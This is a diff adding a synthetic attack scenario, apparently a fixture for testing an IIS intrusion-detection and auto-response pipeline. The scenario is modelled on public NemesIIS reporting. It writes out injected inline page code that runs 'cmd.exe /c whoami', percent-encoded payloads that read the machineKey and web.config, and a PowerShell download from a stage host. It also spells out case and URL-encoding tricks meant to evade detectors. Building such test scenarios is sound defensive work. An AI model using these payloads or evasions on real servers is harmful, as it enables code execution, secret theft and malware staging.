@@ -1,0 +1,60 @@
+# Synthetic scenario (review 1). The atk01/atk02/atk03 behaviours re-sent with the trivial evasions the review
+# named: upper/mixed-case command verbs and code-shape tokens (CMD.EXE /C WHOAMI & ECHO ..., WRITE-OUTPUT, END+SUB,
+# __CTRL, #IF P=), and percent-encoded tokens in the query string (%3C%25 = '<%', %4Dachine%4Bey = MachineKey,
+# %46ile = File). A class C server, so a High here would auto-isolate in Full mode (EDR-anchored only), plus an
+# outbound download from the server to a listed host (AIA-11o, Medium).
+id: atk12_case_and_encoding_evasion
+kind: attack
+title: Case and URL-encoding evasion - upper-case inline code and markers, percent-encoded secret/exec tokens, server download from listed host
+provenance:
+  - 'public: Talos NemesIIS reporting (inline page code, marker echo, machineKey reflection) - re-cased / re-encoded'
+  - 'review 2026-12-12 (case-sensitive verb and code-shape matching; literal matching evaded by percent-encoding)'
+seed: 1212
+domain: corp.example.org
+assets:
+  - {host: web05, ip: 192.0.2.30, site: apps2.example.org, class: C, role: iis, os: WindowsServer2019}
+actors:
+  agent: 203.0.113.71
+  stage: 203.0.113.77
+ioc: [203.0.113.77]
+events:
+  # upper-case inline page code with an exec token, three requests ~1.5 s apart
+  - t: 0
+    type: web_request
+    src: agent
+    method: GET
+    uri: '/:”,1) #IF P=0 END SUB SHARED SUB NEW SYSTEM.DIAGNOSTICS.PROCESS.START(“cmd.exe”,“/c whoami”) END SUB SUB R(__CTRL) #ENDIF /.../default.aspx/'
+    step: VERIFY
+    query: x
+    status: 200
+    ua: 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36'
+    bytes: 380
+    repeat: 3
+    every: 1.5
+    jitter: 0.3
+  - {t: 0.4, type: process_create, image: cmd.exe, parent_image: w3wp.exe, cmdline: 'CMD.EXE /C WHOAMI & ECHO NEMESIIS-END', step: VERIFY}
+  - {dt: 0.1, type: process_create, image: whoami.exe, parent_image: cmd.exe, cmdline: WHOAMI}
+  # percent-encoded inline code in the query: '<% Dim k=GetType(System.Web.Configuration.MachineKeySection) ... %>'
+  - {t: 6, type: web_request, src: agent, method: GET, uri: /default.aspx, query: 'q=%3C%25+Dim+k%3DGetType(System.Web.Configuration.%4Dachine%4BeySection).GetProperty(%22%56alidationKeyInternal%22)+%25%3E', status: 200, ua: 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36', bytes: 610, step: KEY}
+  # '<% Response.Write(System.IO.File.ReadAllText(Server.MapPath("~/web.config"))) %>' with encoded letters
+  - {dt: 2, type: web_request, src: agent, method: GET, uri: /default.aspx, query: 'q=%3C%25+Response.Write(System.IO.%46ile.ReadAllText(Server.%4DapPath(%22~%2Fweb.config%22)))+%25%3E', status: 200, ua: 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36', bytes: 2210, step: KEY}
+  # download from a listed host by a PowerShell child of the worker, upper-case marker
+  - {dt: 1.5, type: process_create, image: powershell.exe, parent_image: w3wp.exe, cmdline: 'powershell.exe -nop -c "iwr http://203.0.113.77/a.bin -OutFile C:\ProgramData\a.bin; WRITE-OUTPUT A1B2-DL:OK"', step: DOWNLOAD}
+  - {dt: 0.3, type: network_conn, image: powershell.exe, dst: stage, dst_port: 80, remote_host: '203.0.113.77', bytes_in: 65536}
+  - {dt: 0.5, type: file_create, image: powershell.exe, path: 'C:\ProgramData\a.bin', size: 65536}
+expected:
+  aia:
+    - {id: AIA-SEQ, confidence: High, via: [web], strict: true}
+    - {id: AIA-01, confidence: Medium, via: [edr]}
+    - {id: AIA-03w, confidence: High, via: [web]}
+    - {id: AIA-05, confidence: High, via: [web]}
+    - {id: AIA-11o, confidence: Medium, via: [edr, fw]}
+  score_band: likely
+  top_confidence: High
+  target_class: C
+  response:
+    A: 'auto: block IP (no expiry, human release), kill process, quarantine file; page now; isolation human-approved (<15 min)'
+    B: 'auto: block IP, kill process tree, quarantine file, recycle app pool; isolation one-click'
+    C: 'auto-isolate + block IP + collect investigation package'
+    D: 'auto-isolate + block IP'
+    E: 'auto-isolate'
